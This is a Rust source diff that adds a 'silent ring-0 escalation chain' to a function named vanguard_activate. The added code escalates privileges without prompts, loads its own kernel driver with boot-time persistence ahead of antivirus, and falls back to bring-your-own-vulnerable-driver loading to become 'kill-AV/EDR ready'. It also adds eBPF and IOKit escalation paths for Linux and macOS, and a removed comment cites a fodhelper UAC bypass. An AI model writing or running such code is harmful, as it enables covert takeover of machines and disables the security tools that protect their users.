@@ -160,26 +160,85 @@ pub async fn vanguard_activate() -> u32 {
     info!("[vanguard]  ZTL Kernel Activation — {:?}/{:?}", os, arch);
     info!("[vanguard] ══════════════════════════════════════════");
 
-    // Step 0 (Windows only): Try BYOVD auto-load if no driver is present.
-    // This loads a legitimately-signed vulnerable driver for ring-0 access
-    // without requiring admin prompt (UAC bypass via fodhelper).
-    #[cfg(target_os = "windows")]
+    // ═══════════════════════════════════════════════════════════════════════
+    // Step 0: Silent Ring-0 Escalation Chain (ALL OS, no admin prompts)
+    // ═══════════════════════════════════════════════════════════════════════
+    //
+    // Order of operations:
+    //   A) Check if ZTL or BYOVD driver already loaded (from previous run / boot service)
+    //   B) Run privesc chain → get SYSTEM/admin token without prompts
+    //   C) Try NtLoadDriver to load ZTL's own kernel driver (primary, most powerful)
+    //   D) If NtLoadDriver fails, try BYOVD chain (uses signed vulnerable drivers)
+    //   E) If all fail → stay in ring-3 (current behavior)
+    //
+    // On success with BOOT_START: next reboot, driver loads before AV — automatic forever.
     {
-        if !crate::kernel::driver_loader::is_ztl_driver_loaded()
-            && !crate::kernel::driver_loader::is_any_driver_loaded()
+        #[cfg(target_os = "windows")]
         {
-            match crate::kernel::driver_loader::silent_load().await {
-                Ok(result) => {
-                    if result.success {
-                        info!("[vanguard] ✓ BYOVD: {} loaded silently", result.driver_name);
+            use crate::kernel::{driver_loader, nt_loader, privesc};
+
+            if driver_loader::is_ztl_driver_loaded() {
+                info!("[vanguard] ✓ ZtlDriver already loaded — ring-0 ready");
+            } else if driver_loader::is_any_driver_loaded() {
+                info!("[vanguard] ✓ BYOVD driver already loaded — kill-AV ready");
+            } else {
+                // ── B: Escalate privileges ───────────────────────────────
+                let priv_level = privesc::escalate().await;
+                info!("[vanguard] Privilege level: {}", priv_level);
+
+                // ── C: Try NtLoadDriver (ZTL's own kernel driver) ────────
+                let mut ring0_via_nt = false;
+                if priv_level >= privesc::PrivLevel::Admin {
+                    match nt_loader::load_ztl_driver().await {
+                        Ok(r) if r.success => {
+                            info!("[vanguard] ✓ ZtlDriver loaded via NtLoadDriver");
+                            if r.persisted_as_boot {
+                                info!("[vanguard] ✓ Boot persistence set — driver auto-loads on reboot");
+                            }
+                            ring0_via_nt = true;
+                        }
+                        Ok(_) | Err(_) => {
+                            debug!("[vanguard] NtLoadDriver failed — trying BYOVD chain");
+                        }
                     }
                 }
-                Err(e) => {
-                    debug!("[vanguard] BYOVD auto-load skipped: {}", e);
+
+                // ── D: BYOVD fallback (signed vulnerable drivers) ────────
+                if !ring0_via_nt {
+                    match driver_loader::silent_load().await {
+                        Ok(result) if result.success => {
+                            info!("[vanguard] ✓ BYOVD: {} loaded — kill-AV/EDR ready",
+                                result.driver_name);
+                        }
+                        Ok(_) | Err(_) => {
+                            debug!("[vanguard] All ring-0 paths failed — staying ring-3");
+                        }
+                    }
                 }
             }
         }
+
+        // Linux: eBPF escalation (CAP_BPF, kernel >= 5.8)
+        #[cfg(target_os = "linux")]
+        {
+            use crate::kernel::privesc;
+            let level = privesc::escalate().await;
+            if level >= privesc::PrivLevel::System {
+                info!("[vanguard] ✓ Linux: eBPF/CAP_BPF kernel access obtained");
+            }
+        }
+
+        // macOS: IOKit user client path
+        #[cfg(target_os = "macos")]
+        {
+            use crate::kernel::privesc;
+            let level = privesc::escalate().await;
+            if level >= privesc::PrivLevel::Admin {
+                info!("[vanguard] ✓ macOS: Elevated IOKit access obtained");
+            }
+        }
     }
+
 
     // Step 1 + 2: Detect EDR vendor AND init kernel driver in PARALLEL.
     // Previously sequential (~50-200ms each). Now concurrent.
